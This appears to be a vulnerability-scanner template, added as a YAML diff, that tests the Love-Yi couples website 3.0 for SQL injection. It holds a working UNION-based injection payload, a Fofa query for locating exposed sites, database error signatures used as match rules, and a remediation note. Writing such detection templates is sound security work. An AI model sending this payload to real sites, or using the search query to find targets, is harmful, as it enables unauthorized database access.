@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-1192-2'
+Name: 'Love-Yi情侣网站3.0存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/page.php?id='' UNION ALL SELECT NULL,NULL,NULL,CONCAT(IFNULL(CAST(USER() AS CHAR),0x20)),NULL-- c'
+    Headers: |-
+      http: //127.0.0.1/page.php?id=
+      Cookie: PHPSESSID=9995uqi2lo93hmm4f9vh8jifq4
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fofa语法
+
+  "img/like.svg" && "2022"
+
+  漏洞POC
+
+  GET /page.php?id=' UNION ALL SELECT NULL,NULL,NULL,CONCAT(IFNULL(CAST(USER() AS CHAR),0x20)),NULL-- c HTTP/1.1
+
+  Cache-Control: no-cache
+
+  Referer: 
+  http://127.0.0.1/page.php?id=
+
+  Cookie: PHPSESSID=9995uqi2lo93hmm4f9vh8jifq4
+
+  Host: 127.0.0.1
+
+  Accept: */*
+
+  Accept-Encoding: gzip, deflate
+
+  Connection: close
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-41291）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1/page.php?id='
+PocType: yaml
+PocNum: 1
+Hash: ""
